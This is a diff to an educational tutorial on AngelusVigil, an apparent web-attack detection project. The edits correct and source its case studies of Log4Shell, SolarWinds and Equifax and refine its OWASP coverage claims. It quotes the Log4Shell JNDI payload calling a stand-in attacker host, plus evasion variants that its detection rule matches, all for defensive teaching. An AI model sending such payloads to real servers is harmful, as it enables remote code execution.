@@ -12,9 +12,9 @@ This is fundamentally different from signature-based detection (like traditional
 
 ### Why It Matters
 
-In December 2021, the Log4Shell vulnerability (CVE-2021-44228) was disclosed. Within hours, attackers were sending requests containing `${jndi:ldap://...}` payloads to millions of servers. WAF vendors scrambled to push rule updates, but many organizations were exposed for days before rules were available. An anomaly detector doesn't need to know the exploit. It can flag a request like this the first time it sees one, as long as its features measure what is unusual about it.
+In December 2021, the Log4Shell vulnerability (CVE-2021-44228) was disclosed. Nine minutes later, a request with a `${jndi:ldap://...}` payload arrived at Cloudflare, and from the next day on, Cloudflare blocked [thousands of them per minute](https://blog.cloudflare.com/exploitation-of-cve-2021-44228-before-public-disclosure-and-evolution-of-waf-evasion-patterns/). Its [first WAF rule](https://blog.cloudflare.com/how-cloudflare-security-responded-to-log4j2-vulnerability/) came after almost 20 hours, and attackers soon disguised the payload to get past simple rules. An anomaly detector doesn't need to know the exploit. It can flag a request like this the first time it sees one, as long as its features measure what is unusual about it.
 
-The 2020 SolarWinds attack (SUNBURST) is another example. The attackers used legitimate-looking HTTP requests to blend in with normal Orion platform traffic. But their request timing, path patterns, and behavioral fingerprints were subtly different from real management traffic. A well-tuned anomaly detector monitoring those signals could have raised early warnings.
+The 2020 SolarWinds attack (SUNBURST) is another example. The attackers used legitimate-looking HTTP requests to blend in with normal Orion platform traffic. But the requests went to servers that had nothing to do with SolarWinds ([Mandiant](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)). A detector that has learned which hosts a server normally contacts could have raised an early warning.
 
 ### How It Works
 
@@ -275,7 +275,7 @@ Keys auto-expire after 15 minutes (`KEY_TTL = 900`), so Redis memory usage stays
 
 ### What It Is
 
-Rule-based detection uses handcrafted patterns to identify known attack types. AngelusVigil's rule engine is inspired by the ModSecurity Core Rule Set (CRS), the open source WAF ruleset used by OWASP.
+Rule-based detection uses handcrafted patterns to identify known attack types. AngelusVigil's rule engine is inspired by the ModSecurity Core Rule Set (CRS), the open source WAF ruleset published by OWASP.
 
 ### Why It Matters
 
@@ -406,7 +406,7 @@ Retraining closes the cycle: stored attacks and a sample of ordinary requests be
 
 ### OWASP Top 10
 
-This project detects attacks from most of the OWASP Top 10 (2021):
+This project detects attacks from several categories of the OWASP Top 10 (2021), above all these four:
 
 - **A03:2021 Injection** - SQL injection, command injection, and cross-site scripting patterns are directly matched by the rule engine and captured by the ML models through feature engineering (high entropy, encoded characters, attack pattern flags)
 - **A07:2021 Identification and Authentication Failures** - Credential stuffing detection via windowed request rates and error rates against login endpoints
@@ -441,7 +441,7 @@ Common weakness enumerations the rule engine targets:
 
 On December 9, 2021, a critical vulnerability in Apache Log4j was publicly disclosed (CVE-2021-44228). The vulnerability allowed remote code execution via JNDI lookups embedded in log messages. Attackers could trigger it by injecting `${jndi:ldap://attacker.com/exploit}` into any field that got logged, including HTTP headers, path parameters, and User-Agent strings.
 
-Within 72 hours, mass scanning was detected across the internet. Cloudflare reported blocking 1.3 million Log4Shell exploit attempts per hour at peak. WAF vendors pushed rules, but organizations running unpatched software without WAFs were wide open.
+Within 72 hours, mass scanning was detected across the internet. On December 12, Cloudflare blocked [about 27,000 Log4Shell requests per minute](https://blog.cloudflare.com/exploitation-of-cve-2021-44228-before-public-disclosure-and-evolution-of-waf-evasion-patterns/) on average. WAF vendors pushed rules, but organizations running unpatched software without WAFs were wide open.
 
 What AngelusVigil makes of such an attack:
 - The rule engine has a dedicated LOG4SHELL pattern (score 0.95) matching `${jndi:` and common evasion variants like `${${lower:j}ndi:}` in the URI, the User-Agent, and the Referer, percent-encoded or not
@@ -456,7 +456,7 @@ The attack involved HTTP requests to internal IP addresses through the public-fa
 
 ### Case Study 3: Equifax Breach via Apache Struts (2017)
 
-The Equifax breach exposed 147 million records through CVE-2017-5638, a remote code execution vulnerability in Apache Struts. Attackers exploited it for months before detection. The exploit payload was delivered in the `Content-Type` HTTP header, bypassing path-based WAF rules.
+The Equifax breach exposed 147 million records through CVE-2017-5638, a remote code execution vulnerability in Apache Struts. Attackers exploited it for months before detection. The exploits seen in March 2017 carried their payload in the `Content-Type` HTTP header, where a rule that only looks at the path does not see it. Equifax had installed an intrusion detection rule for the vulnerability two months before the attack, but an expired certificate kept the system from reading the encrypted traffic ([House Oversight Committee](https://oversight.house.gov/wp-content/uploads/2018/12/Equifax-Report.pdf)).
 
 AngelusVigil only sees what nginx writes to the access log: the request line, the status, the response size, the Referer, and the User-Agent. The `Content-Type` header is not in there, so this payload would have been invisible. What the log does show is the activity after the break-in: unusual paths, atypical response sizes from data exfiltration, and the request patterns of the attacker's tools.
 
@@ -490,4 +490,4 @@ If these questions feel unclear, re-read the relevant sections. The architecture
 
 **Historical context:**
 - [Apache Log4j Security Vulnerabilities](https://logging.apache.org/log4j/2.x/security.html) - The official advisory for Log4Shell. Reading the actual CVE and affected versions gives you context for the detection rule
-- Krebs on Security, "The Capital One Breach" - Detailed timeline of the SSRF attack that exposed 100M records. Understanding the attack chain helps you see why metadata endpoint detection matters
+- Krebs on Security, ["What We Can Learn from the Capital One Hack"](https://krebsonsecurity.com/2019/08/what-we-can-learn-from-the-capital-one-hack/) (2019) - How the misconfigured WAF was tricked into asking the metadata service for credentials. Understanding the attack chain helps you see why metadata endpoint detection matters
